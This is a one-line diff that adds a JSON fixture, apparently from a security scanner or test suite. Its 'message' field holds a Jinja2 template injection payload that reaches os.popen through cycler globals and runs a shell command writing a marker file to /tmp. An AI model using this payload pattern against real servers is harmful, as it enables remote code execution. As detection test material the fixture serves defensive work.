@@ -1,0 +1,1 @@
+{"message": "{{ cycler.__init__.__globals__.__builtins__.__import__('os').popen('printf VEXDS_HIT > /tmp/vexds_hit_f7_5').read() }}"}
